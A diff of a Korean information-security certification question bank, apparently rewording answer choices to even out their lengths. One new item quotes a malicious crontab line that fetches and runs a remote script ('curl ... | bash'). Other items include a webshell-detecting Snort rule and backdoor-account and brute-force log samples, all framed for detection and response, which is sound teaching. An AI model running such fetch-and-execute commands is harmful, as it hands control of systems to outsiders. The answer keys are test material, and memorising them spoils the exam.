+        "법정대리인의 성명·연락처 등 동의에 필요한 최소 정보",
+        "법정대리인의 직장 주소와 연봉 정보",
+        "가족관계증명서 원본 제출을 필수로 요구",
         "법정대리인의 주민등록번호 및 신용카드 정보",
-        "아동의 학교 및 담임교사 확인서"
+        "아동의 학교와 담임교사의 확인서 제출"
       ],
       "answer": 1,
       "explanation": "개인정보 보호법 제22조의2에 따라 14세 미만 아동의 개인정보를 처리할 때에는 그 법정대리인의 동의를 받아야 하며, 법정대리인의 동의를 받기 위하여 필요한 최소한의 정보(성명, 연락처 등)는 아동으로부터 직접 수집할 수 있습니다."
@@ -5119,7 +5119,7 @@ window.INFOSEC_WRITTEN_DATA = {
       "prompt": "정보보호 및 개인정보보호 관리체계(ISMS-P) 구축 시 최고경영진을 위원장으로 구성하여 정보보호 정책 및 예산을 심의·의결하는 기구는?",
       "choices": [
         "노사협의회",
-        "정보보호(보안)위원회",
+        "정보보호위원회",
         "인사위원회",
         "감사위원회",
         "준법지원팀"
@@ -5152,7 +5152,7 @@ window.INFOSEC_WRITTEN_DATA = {
       "subject_name": "5과목: 정보보안 관리 및 법률",
       "prompt": "개인정보 유출 사고 발생 시 개인정보보호위원회가 부과할 수 있는 과징금의 상한 기준(개정 개인정보 보호법)으로 올바른 것은?",
       "choices": [
-        "전체 매출액의 100분의 3(3%) 이하 (위반행위와 관련 없는 매출액 제외)",
+        "전체 매출액의 100분의 3 이하",
         "위반행위 관련 매출액의 100분의 3 이하",
         "연간 영업이익의 100분의 5 이하",
         "정액 5억 원 이하",
@@ -7442,9 +7442,9 @@ window.INFOSEC_PRACTICAL_DATA = {
       "subject_name": "1영역: 단답형 핵심 족보",
       "prompt": "[단답형] 시스템 명령어 실행 취약점(Command Injection)에서 한 줄에 여러 명령어를 연속으로 실행하거나 앞선 명령어의 성공 여부와 상관없이 뒷 명령어를 실행시키는 셸 메타문자는?",
       "choices": [
-        "* (와일드카드)",
-        "$ (변수참조)",
-        "> (리디렉션)",
+        "* (와일드카드, 파일 목록 확장)",
+        "$ (변수 참조, 환경값 치환)",
+        "> (리디렉션, 출력 방향 전환)",
         "; (세미콜론) 또는 | (파이프)"
       ],
       "answer": 4,
@@ -7460,7 +7460,7 @@ window.INFOSEC_PRACTICAL_DATA = {
       "prompt": "[단답형] 자바 시큐어코딩에서 XSS 공격을 방지하기 위해 사용자 입력 문자 중 HTML 특수문자 '<', '>', '&', '\"', '\\''를 안전하게 치환하는 것을 무엇이라 하는가?",
       "choices": [
         "해싱",
-        "HTML 인코딩 (HTML Entity 치환)",
+        "HTML 인코딩",
         "URL 인코딩",
         "Base64 인코딩"
       ],
@@ -7529,10 +7529,10 @@ window.INFOSEC_PRACTICAL_DATA = {
       "subject_name": "1영역: 단답형 핵심 족보",
       "prompt": "[단답형] 웹 서버의 보안 설정을 위해 서버의 상세 소프트웨어 버전(예: Apache/2.4.52) 정보가 HTTP 응답 헤더(Server:)에 노출되지 않도록 Apache에서 설정하는 지시자는?",
       "choices": [
-        "KeepAlive Off",
+        "KeepAlive Off (지속 연결을 비활성화)",
         "ServerTokens Prod 및 ServerSignature Off",
-        "ServerName localhost",
-        "Timeout 60"
+        "ServerName localhost (서버 이름을 localhost로 지정)",
+        "Timeout 60 (요청 타임아웃을 60초로 설정)"
       ],
       "answer": 2,
       "explanation": "ServerTokens Prod는 Server 헤더에 단순히 'Apache'만 출력하고 세부 OS/모듈 버전을 숨기며, ServerSignature Off는 에러 페이지의 서명을 제거합니다.",
@@ -7546,9 +7546,9 @@ window.INFOSEC_PRACTICAL_DATA = {
       "subject_name": "1영역: 단답형 핵심 족보",
       "prompt": "[단답형] 리눅스 /etc/login.defs 파일에서 패스워드의 최대 사용 기간(일수)과 최소 사용 기간을 지정하는 지시자 명칭의 조합은?",
       "choices": [
-        "ACCOUNT_LOCK_DAYS",
-        "PASS_WARN_AGE",
-        "MAX_PASS_AGE",
+        "ACCOUNT_LOCK_DAYS (계정 잠금 기간)",
+        "PASS_WARN_AGE (패스워드 만료 경고 일수)",
+        "MAX_PASS_AGE (최대 사용 기간, 비표준 지시자)",
         "PASS_MAX_DAYS 및 PASS_MIN_DAYS"
       ],
       "answer": 4,
@@ -7563,10 +7563,10 @@ window.INFOSEC_PRACTICAL_DATA = {
       "subject_name": "1영역: 단답형 핵심 족보",
       "prompt": "[단답형] KISA 주요정보통신기반시설 기술적 취약점 분석·평가 기준에서 유닉스 root 계정의 환경변수 파일(.profile, .bashrc 등)의 PATH 설정 시 보안상 가장 위험하여 반드시 제거해야 하는 문자는?",
       "choices": [
-        "/bin",
-        "/sbin",
-        "/usr/bin",
-        "현재 디렉토리를 의미하는 '.'(마침표) 또는 빈 경로(::)"
+        "/bin (시스템 기본 실행 파일 경로)",
+        "/sbin (관리자용 실행 파일 경로)",
+        "/usr/bin (사용자 실행 파일 경로)",
+        "현재 디렉토리를 의미하는 '.' (권장하지 않음)"
       ],
       "answer": 4,
       "explanation": "PATH 환경변수에 현재 디렉토리('.')가 앞에 포함되어 있으면 악의적인 공격자가 해당 디렉토리에 트로이목마 명령어(ls 등)를 두고 root가 실행하도록 유도할 수 있습니다.",
@@ -7584,7 +7584,7 @@ window.INFOSEC_PRACTICAL_DATA = {
         "EternalBlue",
         "POODLE",
         "Shellshock",
-        "Heartbleed (CVE-2014-0160)"
+        "Heartbleed"
       ],
       "answer": 5,
       "explanation": "Heartbleed 취약점은 OpenSSL의 Heartbeat 요청 패킷 길이 검증 누락으로 최대 64KB의 프로세스 메모리(비밀키, 세션쿠키 등)가 평문으로 유출되는 취약점입니다.",
@@ -7600,7 +7600,7 @@ window.INFOSEC_PRACTICAL_DATA = {
       "choices": [
         "pam_unix.so",
         "pam_rootok.so",
-        "pam_faillock.so (또는 pam_tally2.so)",
+        "pam_faillock.so",
         "pam_env.so"
       ],
       "answer": 3,
@@ -7617,7 +7617,7 @@ window.INFOSEC_PRACTICAL_DATA = {
       "choices": [
         "takeown",
         "attrib",
-        "icacls (또는 cacls)",
+        "icacls",
         "net share"
       ],
       "answer": 3,
@@ -7635,7 +7635,7 @@ window.INFOSEC_PRACTICAL_DATA = {
         "LVM",
         "RAID",
         "Swap Partition",
-        "Disk Quota (디스크 쿼터)"
+        "Disk Quota"
       ],
       "answer": 4,
       "explanation": "디스크 쿼터(Quota)는 사용자/그룹의 디스크 블록 사용량 및 아이노드 생성 수를 제한하여 DoS를 방어합니다.",
@@ -7700,10 +7700,10 @@ window.INFOSEC_PRACTICAL_DATA = {
       "subject_name": "1영역: 단답형 핵심 족보",
       "prompt": "[단답형] 데이터 무결성 검증을 위해 리눅스 환경에서 특정 파일(sample.tar.gz)의 SHA-256 해시값을 생성하고 검증하는 표준 명령어는?",
       "choices": [
-        "hash -sha256",
-        "cksum -a 256",
+        "hash -sha256 sample.tar.gz",
+        "cksum -a 256 sample.tar.gz",
         "sha256sum sample.tar.gz",
-        "md5sum -c"
+        "md5sum -c sample.tar.gz"
       ],
       "answer": 3,
       "explanation": "리눅스에서는 sha256sum, sha1sum, md5sum 명령어를 사용하여 표준 체크섬 해시를 계산 및 검증합니다.",
@@ -7749,15 +7749,15 @@ window.INFOSEC_PRACTICAL_DATA = {
       "exam_name": "2회 실기 서술·실무형 분석",
       "subject_id": 2,
       "subject_name": "2영역: 시스템/네트워크 실무",
-      "prompt": "[로그 분석] 다음 웹 서버 로그를 분석하여 공격자가 탈취하고자 한 파일과 시도된 공격 기법을 판단하시오.\n\n10.0.0.88 - - [12/Nov/2026:15:30:12 +0900] \"GET /download.jsp?file=%2e%2e%2f%2e%2e%2f%2e%2e%2fetc%2fpasswd HTTP/1.1\" 200 2410",
+      "prompt": "[시스템 점검] 침해 의심 리눅스 서버의 crontab에서 다음 예약 작업이 발견되었다. 분석과 대응으로 가장 올바른 것은?\n\n*/5 * * * * curl -s http://203.0.113.9/x.sh | bash",
       "choices": [
-        "SQL 인젝션을 통한 관리자 로그인 우회",
-        "서버사이드 템플릿 인젝션(SSTI)",
-        "경로 조작(Path Traversal) 공격을 통한 리눅스 계정 파일(/etc/passwd) 열람",
-        "파일 업로드를 통한 웹셸 실행"
+        "정기 패키지 업데이트 작업이므로 별도 조치 없이 유지하면 된다",
+        "시스템 로그 로테이션 작업으로, logrotate 설정과 비교해 정상 여부만 확인하면 된다",
+        "외부 스크립트를 5분마다 내려받아 실행하는 악성 예약 작업으로, 삭제·차단하고 외부 통신 이력을 조사한다",
+        "관리자의 수동 점검 작업이므로 실행 결과만 확인하면 된다"
       ],
       "answer": 3,
-      "explanation": "%2e%2e%2f는 URL 디코딩 시 '../../'로 변환되며, 상위 디렉토리로 이동하여 시스템의 /etc/passwd 파일을 불법 열람하는 Path Traversal(디렉토리 순회) 공격입니다.",
+      "explanation": "[실무 모범답안]\n1. 판단: 5분마다 외부 IP에서 내려받은 스크립트를 셸로 즉시 실행하는 crontab은 원격 명령 실행 통로를 유지하는 전형적인 지속성 확보(persistence) 수법이다.\n2. 대응: 해당 crontab 항목 제거, 내려받은 스크립트와 URL 보존, 해당 IP·도메인 차단, 같은 IP와의 통신 이력(access.log·secure 로그) 및 계정 추가 여부 확인.\n3. 재발 방지: crontab·시스템 예약작업 변경 모니터링, 웹 취약점 점검과 패치, 아웃바운드 화이트리스트 적용.",
       "type": "essay"
     },
     {
@@ -7768,10 +7768,10 @@ window.INFOSEC_PRACTICAL_DATA = {
       "subject_name": "3영역: 시큐어코딩 진단",
       "prompt": "[시큐어코딩] 다음 취약한 자바 코드의 결함을 진단하고 가장 안전한 수정 코드로 올바른 것은?\n\n[취약한 코드]\nString sql = \"SELECT * FROM member WHERE id = '\" + userID + \"' AND pw = '\" + userPW + \"'\";\nStatement stmt = conn.createStatement();\nResultSet rs = stmt.executeQuery(sql);",
       "choices": [
-        "Statement stmt = conn.createStatement(ResultSet.TYPE_SCROLL_INSENSITIVE, ResultSet.CONCUR_READ_ONLY);",
-        "PreparedStatement pstmt = conn.prepareStatement(\"SELECT * FROM member WHERE id = ? AND pw = ?\");\npstmt.setString(1, userID);\npstmt.setString(2, userPW);\nResultSet rs = pstmt.executeQuery();",
-        "String sql = \"SELECT * FROM member WHERE id = '\" + userID.replace(\"'\", \"\") + \"'\";",
-        "String sql = URLDecoder.decode(userID, \"UTF-8\");"
+        "Statement stmt = conn.createStatement(ResultSet.TYPE_SCROLL_INSENSITIVE, ResultSet.CONCUR_READ_ONLY);\nResultSet rs = stmt.executeQuery(sql); // 조회 옵션만 변경",
+        "PreparedStatement pstmt = conn.prepareStatement(\"SELECT * FROM member WHERE id = ? AND pw = ?\");\npstmt.setString(1, userID); pstmt.setString(2, userPW);",
+        "String sql = \"SELECT * FROM member WHERE id = '\" + userID.replace(\"'\", \"\") + \"'\"; // 따옴표만 제거",
+        "String sql = URLDecoder.decode(userID, \"UTF-8\"); // 입력값 디코딩 후 그대로 사용"
       ],
       "answer": 2,
       "explanation": "문자열 결합 방식의 Statement는 SQL 인젝션에 취약하므로, 위치 홀더(?)를 사용하는 PreparedStatement 객체에 파라미터 바인딩(setString)을 수행해야 안전합니다.",
@@ -7785,10 +7785,10 @@ window.INFOSEC_PRACTICAL_DATA = {
       "subject_name": "2영역: 시스템/네트워크 실무",
       "prompt": "[Snort 룰 분석] 다음 침입탐지 규칙이 탐지하고자 하는 악성 행위로 올바른 것은?\n\nalert tcp any any -> 192.168.1.100 80 (msg:\"WebShell Detection - cmd.jsp\"; content:\"cmd.jsp\"; nocase; content:\"cmd=\"; distance:0; sid:2000001;)",
       "choices": [
-        "외부로의 데이터 대량 유출 시도",
-        "DNS 증폭 반사 공격",
-        "SSH 무차별 대입 공격",
-        "웹 서버(80 포트)로 업로드된 jsp 웹셸(cmd.jsp)을 통한 시스템 명령어 실행 시도"
+        "외부 서버로의 대량 데이터 유출 시도",
+        "DNS 증폭을 이용한 반사 공격 시도",
+        "SSH 계정 무차별 대입 공격 시도",
+        "업로드된 jsp 웹셸을 통한 시스템 명령어 실행"
       ],
       "answer": 4,
       "explanation": "URI나 요청에 cmd.jsp 웹셸 파일과 명령어 파라미터(cmd=)가 포함된 웹셸 악용 행위를 탐지하는 시그니처입니다.",
@@ -7802,10 +7802,10 @@ window.INFOSEC_PRACTICAL_DATA = {
       "subject_name": "2영역: 시스템/네트워크 실무",
       "prompt": "[방화벽 설정] 내부 사설망(192.168.1.0/24)에서 인터넷 웹 서핑(80, 443 포트)만을 허용하고 그 외의 모든 아웃바운드 트래픽을 차단하는 iptables 규칙 세트로 올바른 것은?",
       "choices": [
-        "iptables -A INPUT -p tcp --dport 80 -j DROP",
-        "iptables -F OUTPUT",
-        "iptables -P FORWARD DROP\niptables -A FORWARD -s 192.168.1.0/24 -p tcp -m multiport --dports 80,443 -j ACCEPT\niptables -A FORWARD -m state --state ESTABLISHED,RELATED -j ACCEPT",
-        "iptables -P INPUT ACCEPT"
+        "iptables -P INPUT DROP\niptables -A INPUT -p tcp --dport 80 -j ACCEPT\niptables -A INPUT -p tcp --dport 443 -j ACCEPT",
+        "iptables -F OUTPUT\niptables -P OUTPUT DROP",
+        "iptables -P FORWARD DROP\niptables -A FORWARD -s 192.168.1.0/24 -p tcp -m multiport --dports 80,443 -j ACCEPT",
+        "iptables -P INPUT ACCEPT\niptables -P OUTPUT ACCEPT\niptables -P FORWARD ACCEPT"
       ],
       "answer": 3,
       "explanation": "기본 정책(Policy)을 DROP으로 설정한 후 80, 443 포트 허용 및 세션 응답(ESTABLISHED, RELATED)을 허용하는 상태추적 방화벽 구성이 정답입니다.",
@@ -7819,7 +7819,7 @@ window.INFOSEC_PRACTICAL_DATA = {
       "subject_name": "3영역: 시큐어코딩 진단",
       "prompt": "[시큐어코딩] 파일 업로드 취약점 방어를 위한 3대 안전수칙 중 확장자 검증 시 적용해야 할 올바른 정책은?",
       "choices": [
-        "화이트리스트(Whitelist) 방식으로 허용할 확장자(jpg, png, pdf 등)만 엄격히 허용",
+        "화이트리스트 방식으로 허용할 확장자만 엄격히 허용",
         "클라이언트 측 자바스크립트로만 확장자 검사",
         "확장자를 검사하지 않고 Content-Type만 신뢰",
         "블랙리스트 방식으로 jsp, php, asp 등만 금지"
@@ -7836,10 +7836,10 @@ window.INFOSEC_PRACTICAL_DATA = {
       "subject_name": "2영역: 시스템/네트워크 실무",
       "prompt": "[시스템 분석] 리눅스 시스템 침해사고 분석 중 /etc/passwd 파일에 다음과 같은 계정이 발견되었다. 이 계정의 보안 위험성을 가장 올바르게 지적한 것은?\n\nhacker:x:0:0:root:/root:/bin/bash",
       "choices": [
-        "비밀번호가 x로 잠겨 있어 로그인이 불가능하다.",
-        "UID가 0으로 설정되어 있어 root와 완전히 동일한 최고 관리자 권한을 가진 백도어 계정이다.",
-        "홈 디렉토리가 잘못 설정된 단순 설정 오류이다.",
-        "일반 사용자 계정으로 아무런 위험이 없다."
+        "비밀번호 필드가 x로 잠겨 있어 원격 로그인이 불가능하다.",
+        "UID가 0이어서 root와 동일한 최고 관리자 권한을 가진 백도어 계정이다.",
+        "홈 디렉토리가 잘못 설정된 단순한 설정 오류이다.",
+        "일반 사용자 계정이므로 아무런 위험이 없다."
       ],
       "answer": 2,
       "explanation": "UID가 0이면 계정 이름에 상관없이 리눅스 커널은 최고 관리자 root 권한으로 인식하므로 전형적인 슈퍼유저 권한 백도어 계정입니다.",
@@ -7853,10 +7853,10 @@ window.INFOSEC_PRACTICAL_DATA = {
       "subject_name": "2영역: 시스템/네트워크 실무",
       "prompt": "[로그 분석] 리눅스 /var/log/secure 로그에서 다음과 같은 이력이 지속적으로 기록될 때 분석 내용으로 올바른 것은?\n\nFailed password for invalid user admin from 203.0.113.50 port 45211 ssh2\nFailed password for root from 203.0.113.50 port 45215 ssh2\nFailed password for test from 203.0.113.50 port 45220 ssh2",
       "choices": [
-        "웹 서버 서비스 거부 공격이다.",
-        "외부 IP(203.0.113.50)로부터 SSH 계정 무차별 대입(Brute Force / Dictionary) 공격이 진행 중이다.",
-        "정상적인 관리자의 일상 접속이다.",
-        "ARP 스푸핑 공격이다."
+        "웹 서버에 대한 서비스 지연 공격이다.",
+        "외부 IP로부터 SSH 계정 무차별 대입 공격이 진행 중이다.",
+        "정상적인 관리자의 일상적인 접속 기록이다.",
+        "내부망에서의 ARP 스푸핑 공격이다."
       ],
       "answer": 2,
       "explanation": "동일 IP에서 다수의 관리자 및 기본 계정명으로 짧은 시간 동안 SSH 비밀번호 인증 실패가 반복되는 전형적인 SSH 사전 대입 공격 로그입니다.",
@@ -7904,10 +7904,10 @@ window.INFOSEC_PRACTICAL_DATA = {
       "subject_name": "2영역: 시스템/네트워크 실무",
       "prompt": "[서술형] 리눅스 시스템에서 취약점 점검 스크립트를 작성할 때, 주요 환경변수 및 시스템 설정 파일(/etc/passwd, /etc/shadow)의 적절한 소유자 및 권한 설정 기준으로 올바른 것은?",
       "choices": [
-        "/etc/passwd: 777 / /etc/shadow: 777",
-        "/etc/passwd: root 소유, 644 이하 / /etc/shadow: root 소유, 400 또는 000",
-        "/etc/passwd: 666 / /etc/shadow: 644",
-        "/etc/passwd: 755 / /etc/shadow: 666"
+        "/etc/passwd: 777 / /etc/shadow: 777 (모든 사용자에게 전체 권한 부여)",
+        "/etc/passwd: root 소유 644 이하, /etc/shadow: root 소유 400 또는 000",
+        "/etc/passwd: 666 / /etc/shadow: 644 (소유자·그룹 외 쓰기 허용)",
+        "/etc/passwd: 755 / /etc/shadow: 666 (실행 권한과 쓰기 권한 허용)"
       ],
       "answer": 2,
       "explanation": "kisa 주요기반시설 점검 가이드에 따라 /etc/passwd는 root 소유 644(-rw-r--r--), 패스워드 해시가 들어있는 /etc/shadow는 root 소유 400(-r--------) 이하로 제한해야 안전합니다.",
@@ -7955,10 +7955,10 @@ window.INFOSEC_PRACTICAL_DATA = {
       "subject_name": "2영역: 시스템/네트워크 실무",
       "prompt": "[포렌식 분석] 윈도우 프리페치(Prefetch, .pf) 파일이 수사관 및 포렌식 분석가에게 제공하는 가장 결정적인 정보는 무엇인가?",
       "choices": [
-        "사용자가 입력한 패스워드 평문",
-        "네트워크 카드 MAC 주소",
-        "응용 프로그램의 최근 실행 시간, 실행 횟수, 실행 시 로드된 참조 파일 목록",
-        "삭제된 파일의 완전한 바이너리 원본"
+        "사용자가 입력한 패스워드의 평문 값 전체",
+        "네트워크 카드의 MAC 주소와 IP 정보",
+        "최근 실행 시간과 실행 횟수, 로드된 참조 파일 목록",
+        "삭제된 파일의 완전한 바이너리 원본 전체"
       ],
       "answer": 3,
       "explanation": "윈도우 프리페치(C:\\Windows\\Prefetch)는 응용 프로그램의 최초 및 최근 실행 일시(최대 8회), 실행 횟수, 실행 파일 경로와 DLL 목록을 담고 있어 악성코드 실행 증적 확보에 핵심입니다.",
@@ -7975,7 +7975,7 @@ window.INFOSEC_PRACTICAL_DATA = {
         "TIME_WAIT",
         "CLOSE_WAIT",
         "FIN_WAIT_1",
-        "SYN_RECEIVED (SYN_RECV)",
+        "SYN_RECEIVED",
         "ESTABLISHED"
       ],
       "answer": 4,
@@ -7990,10 +7990,10 @@ window.INFOSEC_PRACTICAL_DATA = {
       "subject_name": "3영역: 시큐어코딩 진단",
       "prompt": "[시큐어코딩] 파일 다운로드 취약점을 방지하기 위해 파일 경로 처리 시 적용해야 할 시큐어코딩 기법으로 올바른 것은?",
       "choices": [
-        "사용자 입력 파라미터를 그대로 new File(param)에 전달",
-        "사용자가 전달한 파일명에서 '..', '/', '\\' 등의 경로 조작 문자를 제거하고 베이스 디렉토리와 결합하여 검증",
-        "GET 대신 POST 방식을 적용",
-        "파일 크기를 10MB로 제한"
+        "사용자 입력 파라미터를 검증 없이 new File(param)에 그대로 전달",
+        "파일명에서 '..', '/', '\\\\' 등 경로 조작 문자를 제거하고 베이스 디렉토리로 검증",
+        "GET 대신 POST 방식을 적용해 파라미터 노출을 막는다",
+        "파일 크기를 10MB로 제한해 대용량 다운로드를 차단한다"
       ],
       "answer": 2,
       "explanation": "파일 다운로드 시 파라미터에서 상위 경로 탐색 문자(../)를 필터링하거나, File.getCanonicalPath()로 정규화된 경로가 허용된 다운로드 루트 디렉토리 내에 위치하는지 검증해야 합니다.",
@@ -8009,7 +8009,7 @@ window.INFOSEC_PRACTICAL_DATA = {
       "choices": [
         "Syslog, Cron, Systemd",
         "SSH, SFTP, HTTPS",
-        "Telnet, FTP, R-commands (rsh, rlogin)",
+        "Telnet, FTP, R-commands",
         "NTP, DNS, DHCP"
       ],
       "answer": 3,
@@ -8024,10 +8024,10 @@ window.INFOSEC_PRACTICAL_DATA = {
       "subject_name": "2영역: 시스템/네트워크 실무",
       "prompt": "[실무 서술] 침해사고 대응 절차(NIST SP 800-61) 4단계의 순서로 올바른 것은?",
       "choices": [
-        "준비(Preparation) -> 탐지 및 분석(Detection & Analysis) -> 봉쇄·제거 및 복구(Containment, Eradication & Recovery) -> 사후 활동(Post-Incident Activity)",
-        "탐지 -> 복구 -> 준비 -> 제거",
-        "분석 -> 준비 -> 봉쇄 -> 보고",
-        "신고 -> 수사 -> 복구 -> 재개"
+        "준비 → 탐지 및 분석 → 봉쇄·제거 및 복구 → 사후 활동",
+        "탐지 → 복구 → 준비 → 제거 순으로 진행한다",
+        "분석 → 준비 → 봉쇄 → 보고 순으로 진행한다",
+        "신고 → 수사 → 복구 → 재개 순으로 진행한다"
       ],
       "answer": 1,
       "explanation": "NIST 침해사고 대응 표준 4단계는 1. 준비 -> 2. 탐지 및 분석 -> 3. 봉쇄, 제거 및 복구 -> 4. 사후 검토 및 활동입니다.",
@@ -8094,10 +8094,10 @@ window.INFOSEC_PRACTICAL_DATA = {
       "subject_name": "2영역: 시스템/네트워크 실무",
       "prompt": "[실무 분석] 침해당한 리눅스 서버에서 숨겨진 프로세스를 찾기 위해 'ps -ef' 결과와 비교 검증해야 하는 커널 가상 파일 시스템 디렉토리는?",
       "choices": [
-        "/proc 디렉토리 내의 숫자(PID) 디렉토리",
-        "/sys 디렉토리",
-        "/etc 디렉토리",
-        "/dev 디렉토리"
+        "/proc 디렉토리 내의 숫자 디렉토리",
+        "/sys 디렉토리 (커널 설정 가상 파일)",
+        "/etc 디렉토리 (시스템 설정 파일)",
+        "/dev 디렉토리 (장치 파일)"
       ],
       "answer": 1,
       "explanation": "루트킷이 ps 명령어를 후킹해 은닉했더라도 커널 메모리를 반영하는 /proc/[PID] 디렉토리를 전수 검사하여 숨겨진 악성 프로세스를 식별할 수 있습니다.",
@@ -8111,10 +8111,10 @@ window.INFOSEC_PRACTICAL_DATA = {
       "subject_name": "3영역: 시큐어코딩 진단",
       "prompt": "[시큐어코딩] 비밀번호 암호화 저장 시 SHA-256과 같은 빠른 해시 함수를 단독으로 사용하는 것이 보안상 취약한 이유와 이에 대한 해결책은?",
       "choices": [
-        "해시 함수는 길이가 짧으므로 평문으로 저장해야 한다.",
-        "MD5로 변경해야 한다.",
-        "SHA-256은 복호화 키가 노출되기 쉬우므로 대칭키로 저장해야 한다.",
-        "GPU를 이용한 초당 수십억 번의 고속 대입(레인보우 테이블) 공격에 취약하므로, PBKDF2나 bcrypt, Argon2를 사용하여 솔트 추가 및 반복 연산(키 스트레칭)을 적용해야 한다."
+        "해시 함수의 출력 길이가 짧으므로 평문으로 저장해야 한다.",
+        "MD5로 변경하면 속도가 빨라져 더 안전하다.",
+        "SHA-256은 복호화 키가 노출되기 쉬우므로 대칭키로 저장하는 것이 안전하다.",
+        "GPU 고속 대입에 취약하므로 PBKDF2·bcrypt·Argon2로 솔트·반복 연산을 적용한다"
       ],
       "answer": 4,
       "explanation": "일반 암호학적 해시는 고속 계산에 최적화되어 있어 무차별 대입 공격에 취약합니다. 솔트(Salt)와 반복 연산을 강제하는 패스워드 전용 단방향 함수(bcrypt 등)를 써야 합니다.",
@@ -8145,7 +8145,7 @@ window.INFOSEC_PRACTICAL_DATA = {
       "subject_name": "4영역: 서술형/관리",
       "prompt": "[서술형] 개인정보보호위원회 고시 「개인정보의 안전성 확보조치 기준」(고시 제2026-9호)에 따른 접속기록 점검 방식으로 가장 옳은 것은?",
       "choices": [
-        "접속기록과 다운로드 상황을 확인·점검할 주기와 방법, 사후조치절차를 내부 관리계획으로 정하고 그에 따라 점검한다",
+        "접속기록과 다운로드 상황의 점검 주기·방법·사후조치절차를 내부 관리계획으로 정하고 점검한다",
         "월 1회 이상 점검해야 한다는 숫자 기준이 고시에 그대로 유지된다",
         "점검 주기는 고시에 고정되어 있으므로 내부 관리계획으로 달리 정할 수 없다",
         "반기 1회 이상 점검하면 충분하고 그 밖의 주기는 자율이다"
@@ -8199,7 +8199,7 @@ window.INFOSEC_PRACTICAL_DATA = {
       "prompt": "리눅스 시스템에서 특정 파일이나 소켓, 네트워크 포트를 열고 있는 프로세스의 PID와 실행 계정 목록을 조회하는 침해사고 분석 명령어는 무엇인가?",
       "choices": [
         "top",
-        "lsof (또는 fuser)",
+        "lsof",
         "netstat",
         "strace",
         "ps"
@@ -8237,7 +8237,7 @@ window.INFOSEC_PRACTICAL_DATA = {
         "1102",
         "4625",
         "4624",
-        "4672 (Special privileges assigned to new logon)",
+        "4672",
         "4720"
       ],
       "answer": 4,
@@ -8326,7 +8326,7 @@ window.INFOSEC_PRACTICAL_DATA = {
       "choices": [
         "CSR",
         "SCEP",
-        "CRL (Certificate Revocation List)",
+        "CRL",
         "OCSP",
         "CA"
       ],
@@ -8382,7 +8382,7 @@ window.INFOSEC_PRACTICAL_DATA = {
         "총 IT 예산의 10% 이상",
         "총 IT 예산의 5% 이상",
         "총 예산의 1% 이상",
-        "총 IT 예산의 100분의 7 (7%) 이상"
+        "총 IT 예산의 100분의 7 이상"
       ],
       "answer": 5,
       "explanation": "[정답: 7% 이상]\n전자금융감독규정 제8조에 따라 금융회사는 총 IT 인력의 5% 이상을 정보보호 전담인력으로 확보하고, 총 IT 예산의 7% 이상을 정보보호 예산으로 편성하도록 권고 및 규정하고 있습니다.",
@@ -8398,7 +8398,7 @@ window.INFOSEC_PRACTICAL_DATA = {
       "choices": [
         "MAC 주소 필터링",
         "인증서 비밀번호 단독",
-        "안전한 다중인증 (2차 인증 / MFA: OTP, SMS, 보안토큰 등)",
+        "안전한 다중인증",
         "IP 주소 화이트리스트 단독",
         "생체인증 단독"
       ],
@@ -8414,11 +8414,11 @@ window.INFOSEC_PRACTICAL_DATA = {
       "subject_name": "실기 단답형",
       "prompt": "NIST SP 800-63B 디지털 신원 가이드라인에서 패스워드 정책에 대해 권고한 내용 중 기존 전통적 정책과 달라진 대표적인 변경점은 무엇인가?",
       "choices": [
-        "특수문자 3종 이상 강제 조합 유지",
-        "30일마다 패스워드 변경 의무화",
-        "주기적인 강제 변경(90일 주기 등) 폐지 권고 및 유출된 패스워드 사전 대조 의무화",
-        "패스워드 길이를 최소 6자리로 단축 권고",
-        "패스워드 힌트 필수 제공"
+        "특수문자 3종 이상을 강제로 조합하도록 유지",
+        "30일마다 패스워드 변경을 의무화",
+        "주기적 강제 변경 폐지 권고, 유출 패스워드 사전 대조 의무화",
+        "패스워드 길이를 최소 6자리로 단축하도록 권고",
+        "패스워드 힌트를 필수로 제공하도록 권고"
       ],
       "answer": 3,
       "explanation": "[정답: 주기적 강제 변경 폐지 및 유출 패스워드 사전 대조]\nNIST 가이드라인은 사용자가 패스워드를 억지로 변경하면서 패턴을 단순화하는 부작용을 막기 위해 주기적 강제 변경을 폐지하고, 최소 8자 이상(권장 12자 이상) 및 기유출 데이터베이스 대조를 권고합니다.",
@@ -8432,11 +8432,11 @@ window.INFOSEC_PRACTICAL_DATA = {
       "subject_name": "실기 단답형",
       "prompt": "사이버 킬체인(Cyber Kill Chain) 7단계 모델 중 공격자가 시스템 침투 후 내부 정찰 및 다른 시스템으로 권한을 확대해 나가는 횡적 이동(Lateral Movement)의 기반이 되는 단계는?",
       "choices": [
-        "Command & Control (명령제어) 및 Actions on Objectives",
-        "Reconnaissance (정찰)",
-        "Delivery (전달)",
-        "Exploitation (취약점 공격)",
-        "Weaponization (무기화)"
+        "Command & Control 및 Actions on Objectives",
+        "Reconnaissance (정찰) 단계로, 침투 전 정보 수집",
+        "Delivery (전달) 단계로, 악성코드 전달",
+        "Exploitation (취약점 공격) 단계",
+        "Weaponization (무기화) 단계로, 공격 도구 제작"
       ],
       "answer": 1,
       "explanation": "[정답: Command & Control (C2)]\n악성코드가 설치(Installation)된 후 C2 채널을 확립하여 공격자의 원격 명령을 수신하고, 이를 통해 내부 침투 심화 및 목적 달성(Actions on Objectives) 단계로 진입합니다.",
@@ -8471,7 +8471,7 @@ window.INFOSEC_PRACTICAL_DATA = {
         "systemctl",
         "iptables",
         "sysctl",
-        "auditctl (또는 auditd)",
+        "auditctl",
         "logrotate"
       ],
       "answer": 4,
@@ -8490,7 +8490,7 @@ window.INFOSEC_PRACTICAL_DATA = {
         "NDR",
         "XDR",
         "SIEM",
-        "SOAR (Security Orchestration, Automation and Response)"
+        "SOAR"
       ],
       "answer": 5,
       "explanation": "[정답: SOAR]\nSIEM이 로그 수집 및 상관분석에 초점을 맞춘다면, SOAR은 워크플로우 오케스트레이션과 플레이북 기반 자동화 대응을 결합하여 침해사고 대응 속도를 획기적으로 단축합니다.",
@@ -8504,11 +8504,11 @@ window.INFOSEC_PRACTICAL_DATA = {
       "subject_name": "실기 단답형",
       "prompt": "단말기(엔드포인트)에서 발생하는 프로세스 동작, 네트워크 연결, 파일 변경 등을 행위 기반으로 실시간 모니터링하고 악성 행위 탐지 시 즉시 프로세스를 격리하는 보안 기술은?",
       "choices": [
-        "EPP 단독",
-        "EDR (Endpoint Detection and Response)",
-        "방화벽",
+        "EPP 단독 (설치형 백신)",
+        "EDR (엔드포인트 탐지·대응)",
+        "방화벽 (네트워크 접근 차단)",
